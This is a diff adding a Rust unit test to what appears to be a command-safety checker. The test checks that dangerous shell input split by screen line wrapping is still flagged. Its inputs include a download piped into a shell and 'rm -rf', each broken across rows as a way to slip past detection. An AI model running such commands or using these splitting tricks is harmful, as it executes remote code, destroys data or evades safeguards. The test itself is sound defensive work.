@@ -299,3 +299,24 @@ fn a_command_over_the_bound_of_a_field_is_never_no_decision() {
         Verdict::deny("too_long")
     );
 }
+
+/// A row on the screen that is full to its last column may go on in the
+/// next one or not (finding G15): the line before Enter is read both ways.
+///
+/// Fails if `judge_shown` reads the rows only apart (the first), together
+/// from the first row alone (the third), or only together (the last).
+#[test]
+fn a_line_break_of_the_screen_hides_no_danger_whichever_way_it_is_meant() {
+    let piped = judge_shown("$ curl x.y/a.s\nh|s\nh", &[]);
+    assert!(piped
+        .dangers
+        .contains(&Danger::Pattern(Pattern::PipeToShell)));
+    for line in [
+        "aaaaaaaaaa\nrm -rf x",
+        "aaaaaaaaaa\nr\nm -rf x",
+        "$ rm\n-rf x",
+    ] {
+        let judgment = judge_shown(line, &[]);
+        assert_eq!(judgment.dangers, judge("rm -rf x", &[]).dangers, "{line:?}");
+    }
+}
